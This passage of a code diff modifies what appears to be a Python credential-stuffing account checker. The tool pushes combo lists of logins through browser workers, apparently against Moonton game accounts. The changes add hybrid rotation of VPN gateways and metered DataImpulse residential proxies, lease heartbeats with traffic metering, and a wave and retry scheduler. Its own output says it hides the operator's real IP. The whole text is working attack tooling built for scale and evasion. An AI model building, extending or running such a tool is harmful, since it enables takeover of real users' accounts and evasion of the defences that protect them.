-                while _VPNPOOL_CFG.get('api_lease_id') == api_lease_id:
+                while _VPNPOOL_CFG.get('api_lease_id') == api_lease_id and not _VPNPOOL_CFG.get('api_lease_dead'):
                     await asyncio.sleep(_hb_wait)
-                    if _VPNPOOL_CFG.get('api_lease_id') != api_lease_id:
+                    if _VPNPOOL_CFG.get('api_lease_id') != api_lease_id or _VPNPOOL_CFG.get('api_lease_dead'):
                         break
                     _hb_wait = 10.0
+                    _td_hb = None
                     try:
                         _hb_body = {'lease_id': api_lease_id}
-                        _td_hb = _METER_PROXY.peek_delta() if _METER_PROXY is not None else None
-                        if _td_hb and (_td_hb['tx'] or _td_hb['rx']):
-                            _hb_body['traffic_delta'] = _td_hb
+                        _td_hb = _attach_meter_traffic(_hb_body)
                         hc, hres = await _gw_api_call(
                             vpn_api_url, vpn_api_token, 'POST', '/heartbeat',
                             _hb_body, timeout_s=10.0,
                         )
-                        if _METER_PROXY is not None and _td_hb and hc in (200, 403):
-                            _METER_PROXY.commit_delta(_td_hb)
+                        if hc not in (200, 403, 404):
+                            _rollback_meter_traffic(_td_hb)
+                        _sig_hb = _handle_broker_response_signal(hc, hres if isinstance(hres, dict) else None, source='heartbeat')
+                        if _sig_hb in ('quota_exceeded', 'promote_to_vpn'):
+                            break
                         if hc == 200:
                             _hb_wait = _hb_ok_wait
                         elif hc in (401, 403, 404):
@@ -7950,8 +8418,10 @@ async def async_main():
                             hb_err = (hres.get('error') or hres.get('detail') or '') if isinstance(hres, dict) else ''
                             dbg(f"ufasproxy heartbeat HTTP {hc}: {hb_err}")
                     except asyncio.CancelledError:
+                        _rollback_meter_traffic(_td_hb)
                         raise
                     except Exception as he:
+                        _rollback_meter_traffic(_td_hb)
                         dbg(f"ufasproxy heartbeat err: {he}")
             _api_hb_task = asyncio.create_task(_api_heartbeat_loop())
         if vpn_coord and vpn_coord.ovpn_files:
@@ -7986,16 +8456,40 @@ async def async_main():
                 p_out(f"\n  {c(RED)}{BD}[!] {_empty_msg}{W}")
                 p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
                 return False
-            if vpn_api_url and _VPNPOOL_CFG.get('lease_mode') == 'dataimpulse':
-                # Save DataImpulse quota on startup: probe only slot 0 once through metering proxy instead of all N slots
-                p_out(f"{c(CYAN)}[*] Verifying DataImpulse metered proxy (1 lightweight probe)...{W}")
-                ranked = await test_proxies([raw_p[0]], concurrency=1, timeout_s=6.0, max_ping_ms=6000, allow_waf_fallback=True)
-                if ranked:
-                    good_proxies = [(rp, parse_proxy(rp)) for rp in raw_p if parse_proxy(rp)]
-                    fast_cap = good_proxies
-                    p_out(f"{c(GREEN)}[*] DataImpulse metered pool active ({len(fast_cap)} slots, exact TCP meter ON) ✓{W}")
-                else:
-                    fast_cap = []
+            if vpn_api_url and _METER_PROXY is not None:
+                vpn_raw = [rp for rp in raw_p if not _is_metered_slot_url(rp)]
+                di_raw = [rp for rp in raw_p if _is_metered_slot_url(rp)]
+                vpn_good = []
+                if vpn_raw:
+                    p_out(f"{c(CYAN)}[*] Ranking {len(vpn_raw)} VPN gateway proxies by Moonton RTT...{W}")
+                    v_ranked = await test_proxies(vpn_raw, concurrency=20, timeout_s=4.5, max_ping_ms=4500)
+                    if v_ranked:
+                        seen_vp = {rp for rp, _ in v_ranked}
+                        v_extra = []
+                        for rp in vpn_raw:
+                            if rp not in seen_vp:
+                                parsed_p = parse_proxy(rp)
+                                if parsed_p:
+                                    v_extra.append((rp, parsed_p))
+                                    _maybe_rotate_vpnpool_slot(parsed_p)
+                        vpn_good = list(v_ranked) + v_extra
+                    else:
+                        vpn_good = list(await test_proxies(vpn_raw, concurrency=16, timeout_s=8, max_ping_ms=8000, allow_waf_fallback=True))
+                di_good = []
+                if di_raw:
+                    # Save DataImpulse quota on startup: probe only 1 metered slot once instead of all N slots
+                    p_out(f"{c(CYAN)}[*] Verifying DataImpulse metered proxy (1 lightweight probe)...{W}")
+                    ranked = await test_proxies([di_raw[0]], concurrency=1, timeout_s=6.0, max_ping_ms=6000, allow_waf_fallback=True)
+                    if ranked:
+                        di_good = [(rp, parse_proxy(rp)) for rp in di_raw if parse_proxy(rp)]
+                fast_cap = vpn_good + di_good
+                if fast_cap:
+                    if vpn_good and di_good:
+                        p_out(f"{c(GREEN)}[*] Hybrid pool active ({len(vpn_good)} VPN direct + {len(di_good)} DI metered, exact TCP meter ON) ✓{W}")
+                    elif di_good:
+                        p_out(f"{c(GREEN)}[*] DataImpulse metered pool active ({len(di_good)} slots, exact TCP meter ON) ✓{W}")
+                    else:
+                        p_out(f"{c(GREEN)}[*] Using {len(vpn_good)} VPN gateway proxies ✓{W}")
             elif vpn_api_url and not getattr(args, 'retest_proxies', False):
                 # Quick latency sort (4.5s cap) ranks fastest first; rotate slow/405 slots in background instead of shrinking pool
                 p_out(f"{c(CYAN)}[*] Ranking {len(raw_p)} gateway proxies by Moonton RTT...{W}")
@@ -8112,7 +8606,11 @@ async def async_main():
                     can_rot = vpn_coord is not None and (len(vpn_coord.ovpn_files) > 1 or bool(vpn_coord.vpn_cmd))
                     ctx_age = stats['checked'] - min(sl['state'].get('born_chk', 0) for sl in browser_slots)
                     any_recycling = any(sl['state'].get('recycling', False) for sl in browser_slots)
-                    act, info = _PERF.decide_action(avail_mb, can_rot, ctx_age, any_recycling, ram_floor_mb=_ram_floor)
+                    act, info = _PERF.decide_action(
+                        avail_mb, can_rot, ctx_age, any_recycling,
+                        ram_floor_mb=_ram_floor,
+                        ctx_age_limit=(3000 if _METER_PROXY is not None else 0),
+                    )
                     if act == 'NONE':
                         continue
                     _PERF.last_action_t = time.monotonic()
@@ -8176,6 +8674,14 @@ async def async_main():
             fail_count = 0
             b_idx = wid % max(1, len(browser_slots))
             b_slot = browser_slots[b_idx]
+            w_is_metered = _is_metered_slot_url(p_info)
+            if w_is_metered and p_info:
+                w_pool = [p_info]
+            elif _METER_PROXY is not None and live_pool:
+                w_pool = [p for p in live_pool if not _is_metered_slot_url(p)] or ([p_info] if p_info else live_pool)
+            else:
+                w_pool = live_pool
+            w_tabs = 1 if w_is_metered else tabs_per_ctx
             async def _ensure_slot(force_relaunch: bool = False, stale_browser=None):
                 return await ensure_browser_slot(b_idx, force_relaunch=force_relaunch, stale_browser=stale_browser)
             while (combo_q.pending > 0) and not (wave_limit and _checked_plus_pending() >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
@@ -8184,13 +8690,13 @@ async def async_main():
                 try:
                     cur_b = await _ensure_slot(force_relaunch=(fail_count >= 6 and b_slot['state']['active'] == 0))
                     await run_worker(
-                        wid, queue, combo_q, cur_b, dm, p_info, live_pool,
+                        wid, queue, combo_q, cur_b, dm, p_info, w_pool,
                         ensure_browser=_ensure_slot, browser_state=b_slot['state'],
                         acct_retries=acct_retries, wave_limit=wave_limit, wave_idx=wave_idx,
                         vpn_coord=vpn_coord, valid_lookup_q=valid_lookup_q,
-                        tabs_per_ctx=tabs_per_ctx,
-                        shared_browser=(len(browser_slots) < spawn_w or tabs_per_ctx > 1),
-                        err_retry_map=pass_err_map,
+                        tabs_per_ctx=w_tabs,
+                        shared_browser=(len(browser_slots) < spawn_w or w_tabs > 1),
+                        err_retry_map=(None if w_is_metered else pass_err_map),
                     )
                     if combo_q.pending <= 0 or (wave_limit and _checked_plus_pending() >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                         break  # wave finished / all items processed
@@ -8234,7 +8740,10 @@ async def async_main():
                 for _ck in [k for k, v in _VPNPOOL_CFG['cooldown'].items() if v <= _now_cd]:
                     _VPNPOOL_CFG['cooldown'].pop(_ck, None)
                 checked_before = stats['checked']
-                wave_limit = checked_before + WAVE_REFRESH_EVERY
+                _hw_wave = _detect_vps_hw()
+                _ram_pressured = bool(_hw_wave.get('avail_mb', 0) > 0 and _hw_wave.get('avail_mb', 0) < (520.0 if _hw_wave.get('no_swap') else 420.0))
+                _eff_wave_every = 3000 if (_METER_PROXY is not None and not _ram_pressured) else WAVE_REFRESH_EVERY
+                wave_limit = checked_before + _eff_wave_every
                 num_workers = min(NUM_CONTEXTS, max(1, combo_q.pending))
                 if num_workers < _PERF.max_workers:
                     _PERF.max_workers = num_workers
@@ -8251,7 +8760,8 @@ async def async_main():
                 tasks = []
                 _pass_err_map = err_retry_map if err_retry_pass == 0 else None
                 for i in range(num_workers):
-                    p_info = proxy_assignments[(i + wave_idx) % NUM_CONTEXTS] if PROXY_ENABLED else None
+                    _p_idx = i if (_METER_PROXY is not None) else ((i + wave_idx) % NUM_CONTEXTS)
+                    p_info = proxy_assignments[_p_idx % NUM_CONTEXTS] if PROXY_ENABLED else None
                     tasks.append(asyncio.create_task(worker_with_restart(i, p_info, wave_limit=wave_limit, wave_idx=wave_idx, pass_err_map=_pass_err_map)))
 
                 await asyncio.gather(*tasks)
@@ -8268,7 +8778,7 @@ async def async_main():
                     aborted_on_errors = True
                     break
                 if combo_q.pending <= 0:
-                    if err_retry_pass < 1 and err_retry_map:
+                    if err_retry_pass < 1 and err_retry_map and _VPNPOOL_CFG.get('lease_mode') != 'dataimpulse':
                         _rc_n = _prepare_err_recheck(err_retry_map, load_done(), combo_q, acct_retries)
                         if _rc_n > 0:
                             err_retry_pass += 1
@@ -8343,19 +8853,17 @@ async def async_main():
             _url_rel = _VPNPOOL_CFG.get('api_url', '')
             _tok_rel = _VPNPOOL_CFG.get('api_token', '')
             if _url_rel:
+                _rel_payload = {'lease_id': _lid_rel}
+                _td_rel = _attach_meter_traffic(_rel_payload)
                 try:
-                    _rel_payload = {'lease_id': _lid_rel}
-                    _td_rel = _METER_PROXY.peek_delta() if _METER_PROXY is not None else None
-                    if _td_rel and (_td_rel['tx'] or _td_rel['rx']):
-                        _rel_payload['traffic_delta'] = _td_rel
                     _rc_rel, _ = await _gw_api_call(_url_rel, _tok_rel, 'POST', '/release', _rel_payload, timeout_s=4.0)
-                    if _METER_PROXY is not None and _td_rel and _rc_rel in (200, 403):
-                        _METER_PROXY.commit_delta(_td_rel)
+                    if _rc_rel not in (200, 403, 404):
+                        _rollback_meter_traffic(_td_rel)
                     if _rc_rel in (200, 404):
                         _VPNPOOL_CFG['api_lease_id'] = ''
                         _VPNPOOL_CFG['api_token'] = ''
                 except BaseException:
-                    pass
+                    _rollback_meter_traffic(_td_rel)
             else:
                 _VPNPOOL_CFG['api_lease_id'] = ''
                 _VPNPOOL_CFG['api_token'] = ''
@@ -8366,7 +8874,6 @@ async def async_main():
                 await _METER_PROXY.stop()
             except BaseException:
                 pass
-            _METER_PROXY = None
         if _pending_w:
             try:
                 await asyncio.wait_for(asyncio.gather(*_pending_w, return_exceptions=True), timeout=2.0)
@@ -8411,13 +8918,25 @@ async def async_main():
                 finally:
                     valid_lookup_q.task_done()
             stats['lookup_pending'] = 0
+        if _CACHE_SAVE_TASK is not None and not _CACHE_SAVE_TASK.done():
+            _CACHE_SAVE_TASK.cancel()
         if _CACHE_DIRTY:
             _save_static_cache()
-        stats['status'] = (
-            'VPN_LEASE_LOST' if (aborted_on_errors and _VPNPOOL_CFG.get('api_lease_dead'))
-            else ('ABORTED' if aborted_on_errors else ('STOPPED' if interrupted else ('DONE' if work_finished else 'ABORTED')))
-        )
+        _ex_r = str(stats.get('exit_reason') or _VPNPOOL_CFG.get('exit_reason') or '')
+        if _ex_r == 'quota_exceeded':
+            stats['exit_reason'] = 'quota_exceeded'
+            stats['status'] = 'QUOTA_EXCEEDED'
+        elif _ex_r == 'promote_to_vpn':
+            stats['exit_reason'] = 'promote_to_vpn'
+            stats['status'] = 'PROMOTE_TO_VPN'
+        else:
+            stats['status'] = (
+                'VPN_LEASE_LOST' if (aborted_on_errors and _VPNPOOL_CFG.get('api_lease_dead'))
+                else ('ABORTED' if aborted_on_errors else ('STOPPED' if interrupted else ('DONE' if work_finished else 'ABORTED')))
+            )
         _flush_status_json()
+        _STATUS_FLUSH_CB = None
+        _METER_PROXY = None
         if _TUI_ACTIVE:
             render_dashboard(force=True)
             _TUI_ACTIVE = False
